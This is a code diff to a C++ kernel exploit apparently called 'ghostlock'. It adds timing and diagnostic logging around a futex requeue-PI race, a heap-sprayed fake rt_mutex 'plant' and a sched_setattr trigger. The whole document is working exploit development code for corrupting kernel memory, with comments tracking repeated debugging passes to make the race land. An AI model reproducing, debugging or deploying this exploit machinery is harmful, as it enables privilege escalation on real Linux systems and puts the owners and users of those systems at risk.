@@ -17,6 +17,8 @@
 #include "race/trigger_guard.hpp"
 #include "support/trial_log.hpp"
 
+#include <cstring>
+
 using namespace ghostlock;
 
 namespace {
@@ -122,6 +124,10 @@ namespace ghostlock::race {
         support::trial_thread_event("owner", "start");
         support::trial_futex_snap("owner_start", &race->wait_futex,
                                   &race->target_futex, &race->chain_futex);
+        /* pass6.8 (DIAGNOSIS13 §3): owner timeline - the timestamps that prove
+         * owner_chain_done is not a chain-settled signal (it is set AFTER
+         * route_done, i.e. after every healthy arm window). */
+        pr_info("owner start t=%lldus\n", support::trial_now_us());
         long lock_target = support::futex_op(
             &race->target_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
         if (lock_target != 0) pr_error("owner lock target errno=%d\n", errno);
@@ -143,6 +149,19 @@ namespace ghostlock::race {
          * which the trigger walk needs. */
         support::futex_op(&race->chain_futex, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0);
         race->owner_chain_done.store(1);
+        /* pass6.8 (DIAGNOSIS13 §3): owner timeline points + the requeue ->
+         * owner_chain_done delta. route_done_at_store=1 (the waiter releases
+         * chain_futex only AFTER route_done) proves the store lands AFTER every
+         * healthy arm window - the pass6.7 gate was inverted. */
+        {
+            const long long t_acq = support::trial_now_us();
+            const long long rq = race->requeue_issued_us.load();
+            const long long delta = rq > 0 ? t_acq - rq : -1;
+            pr_info("owner chain_acquired t=%lldus\n", t_acq);
+            pr_info("owner chain_done store t=%lldus requeue_to_done_us=%lld "
+                    "route_done_at_store=%d\n",
+                    t_acq, delta, race->route_done.load());
+        }
         /* pass6.2: after the chain lock is held (the store->lock window above
          * stays free of durable I/O - the requeue precondition). */
         support::trial_thread_event("owner", "chain_acquired");
@@ -249,6 +268,10 @@ namespace ghostlock::race {
                         race->consumer_go.load() != seq)
                         break;
                     race->consumer_calls.fetch_add(1);
+                    /* pass6.8 (DIAGNOSIS13 §3): monotonic per-run arm id so a
+                     * multi-attempt trace is unambiguous (arm-decision / fire /
+                     * outcome lines all carry it). */
+                    const int32_t arm_id = race->arm_id.fetch_add(1) + 1;
                     race->consumer_inflight.store(1);
                     errno = 0;
                     /* rotate the nice every call; (calls%19)+1 is what makes
@@ -303,6 +326,19 @@ namespace ghostlock::race {
                         snprintf(guard_token, sizeof(guard_token), "abort:%s",
                                  verdict.reason);
                     }
+                    /* pass6.8 (DIAGNOSIS13 §3): the arm-decision table - ONE
+                     * line = the whole decision (each precondition PASS/FAIL +
+                     * the REFUTED owner_chain_done gate + the verdict). Logged
+                     * at arm-decision time (before the critical section), so a
+                     * direct flush is contract-safe. Replaces the old bare
+                     * reason= abort as the decision record. */
+                    {
+                        char decision[512];
+                        const std::size_t dn = trigger_guard_decision_line(
+                                decision, sizeof(decision), arm_id, seq,
+                                guard_state);
+                        if (dn > 0) pr_info("%s", decision);
+                    }
                     if (calls_this_seq == 0) {
                         /* pass6.4 R1: expect=/cur= fields make word drift
                          * forensic-only (it no longer aborts). */
@@ -313,13 +349,13 @@ namespace ghostlock::race {
                         if (n > 0) pr_info("%s", chainstate);
                     }
                     if (!verdict.ok) {
-                        pr_warning("TRIGGER-GUARD ABORT attempt=%d reason=%s "
-                                   "requeue_errno=%d pi_blocked_on=%d "
-                                   "target_word=%u chain_word=%u\n",
-                                   seq, verdict.reason,
-                                   guard_state.requeue_errno,
-                                   guard_state.requeue_errno == EDEADLK ? 1 : 0,
-                                   guard_state.target, guard_state.chain);
+                        /* pass6.8 (DIAGNOSIS13 §3): the decision line above is
+                         * the full record; this compact tag preserves the
+                         * greppable token + attempt/arm_id correlation (the old
+                         * multi-field reason= abort is replaced). */
+                        pr_warning("TRIGGER-GUARD ABORT arm_id=%d attempt=%d "
+                                   "reason=%s\n",
+                                   arm_id, seq, verdict.reason);
                         race->consumer_go.store(0);
                         race->consumer_inflight.store(0);
                         break;
@@ -386,6 +422,45 @@ namespace ghostlock::race {
                             }
                         }
                     }
+                    /* pass6.8 (DIAGNOSIS13 §3): page-liveness snapshot at the
+                     * re-read - the on-device substitute for the kernel-read we
+                     * do not have. Records the rb_leftmost word we are about to
+                     * arm over + whether it is 0 (the pass6.7 empty-cache
+                     * expectation), the canary verdict, and the divergence
+                     * count. Buffered here (pure memory) and flushed after the
+                     * critical section. rb_leftmost==0 + canary=ok is the
+                     * healthy signature; non-zero on a canary-OK page is the
+                     * dangle/foreign signal to catch BEFORE the walk. */
+                    char pageline[256];
+                    pageline[0] = 0;
+                    {
+                        bool rb_valid = false;
+                        std::uint64_t rb_leftmost = 0;
+                        const unsigned char *pb0 =
+                                session::g_exploit_session.heap.skb_buffer.get();
+                        if (pb0 != nullptr) {
+                            rb_leftmost = memory::rt_mutex_plant_rb_leftmost(
+                                    {reinterpret_cast<const std::byte *>(pb0),
+                                     attack::kPayloadChunkSize},
+                                    plant_spec, &rb_valid);
+                        }
+                        const char *canary =
+                                plant_chk.ok
+                                        ? "ok"
+                                        : (std::strcmp(plant_chk.field,
+                                                       "canary") == 0
+                                                   ? "diverged"
+                                                   : "unreached");
+                        (void) snprintf(
+                                pageline, sizeof(pageline),
+                                "PAGELIVE arm_id=%d attempt=%d "
+                                "rb_leftmost=%016zx empty=%d canary=%s "
+                                "check=%s diffs=%zu",
+                                arm_id, seq,
+                                static_cast<std::size_t>(rb_leftmost),
+                                (rb_valid && rb_leftmost == 0) ? 1 : 0, canary,
+                                plant_chk.field, diff_n);
+                    }
                     long sched_ret = -1;
                     int sched_errno = 0;
                     long long t_arm = 0;
@@ -397,12 +472,13 @@ namespace ghostlock::race {
                         (void) snprintf(
                                 trig_line, sizeof(trig_line),
                                 "[route] trigger_diag tag=sched_setattr tid=%d "
-                                "nice=%d call=%d wait_futex=%u target_futex=%u "
-                                "chain_futex=%u owner_chain_done=%d "
-                                "requeue_errno=%d pi_blocked_on=%d "
-                                "elapsed_ms=%lld",
+                                "nice=%d call=%d arm_id=%d wait_futex=%u "
+                                "target_futex=%u chain_futex=%u "
+                                "owner_chain_done=%d requeue_errno=%d "
+                                "pi_blocked_on=%d elapsed_ms=%lld",
                                 tid, consumer_nice,
-                                race->consumer_calls.load(), race->wait_futex,
+                                race->consumer_calls.load(), arm_id,
+                                race->wait_futex,
                                 race->target_futex, race->chain_futex,
                                 race->owner_chain_done.load(),
                                 race->requeue_errno.load(),
@@ -416,8 +492,10 @@ namespace ghostlock::race {
                     /* [CRITICAL-END] */
                     if (!plant_chk.ok) {
                         /* no syscall was issued: end the attempt cleanly */
-                        pr_warning("PLANT_RECYCLED field=%s lock=%016zx "
-                                   "off=%zu diffs=%zu\n",
+                        pr_info("%s\n", pageline);
+                        pr_warning("PLANT_RECYCLED arm_id=%d attempt=%d "
+                                   "field=%s lock=%016zx off=%zu diffs=%zu\n",
+                                   arm_id, seq,
                                    plant_chk.field, (size_t) plant_lock,
                                    plant_chk.off, diff_n);
                         /* pass6.7 (DIAGNOSIS12 §6): the full divergence list -
@@ -433,21 +511,26 @@ namespace ghostlock::race {
                                        (size_t) diffs[di].want,
                                        (size_t) diffs[di].got);
                         }
-                        pr_warning("TRIGGER-GUARD ABORT attempt=%d "
+                        pr_warning("TRIGGER-GUARD ABORT arm_id=%d attempt=%d "
                                    "reason=plant-recycled requeue_errno=%d\n",
-                                   seq, race->requeue_errno.load());
+                                   arm_id, seq, race->requeue_errno.load());
                         race->consumer_go.store(0);
                         race->consumer_inflight.store(0);
                         break;
                     }
-                    /* flush the buffered stamp, then the uniform audit and
-                     * the measured deltas (deposit -> re-read -> arm). */
+                    /* flush the buffered stamps (page-liveness + trigger), then
+                     * the uniform audit and the measured deltas (deposit ->
+                     * re-read -> arm). The SYSPOST is the process-survived-the-
+                     * syscall outcome (Part 2.4); the W1 verify that follows
+                     * carries the same arm_id (Part 2.4). */
+                    pr_info("%s\n", pageline);
                     pr_info("%s\n", trig_line);
-                    pr_info("SYSPOST tag=sched_setattr ret=%ld errno=%d "
-                            "t=%lldus\n",
-                            sched_ret, sched_errno, t_after);
-                    pr_info("ARM_TIMING deposit_to_reread_us=%lld "
+                    pr_info("SYSPOST tag=sched_setattr arm_id=%d attempt=%d "
+                            "ret=%ld errno=%d t=%lldus\n",
+                            arm_id, seq, sched_ret, sched_errno, t_after);
+                    pr_info("ARM_TIMING arm_id=%d deposit_to_reread_us=%lld "
                             "reread_to_arm_us=%lld trigger_us=%lld\n",
+                            arm_id,
                             t_reread - race->armed_deposit_us.load(),
                             t_arm - t_reread, t_after - t_arm);
                     if (sched_ret != 0) {
@@ -519,6 +602,9 @@ ghostlock::route::RouteStatus ghostlock::race::PiRace::run() noexcept {
     long rq = support::futex_op(&wait_futex, FUTEX_CMP_REQUEUE_PI, 1,
                                 reinterpret_cast<void *>(1),
                                 &target_futex, 0);
+    /* pass6.8 (DIAGNOSIS13 §3): stamp the requeue-issue time for the owner
+     * timeline's requeue -> owner_chain_done delta. */
+    requeue_issued_us.store(support::trial_now_us());
     pr_info("[route] CMP_REQUEUE_PI ret=%ld errno=%d; waiting route_done\n",
             rq, errno);
     support::trial_stage("requeue_pi_issued");
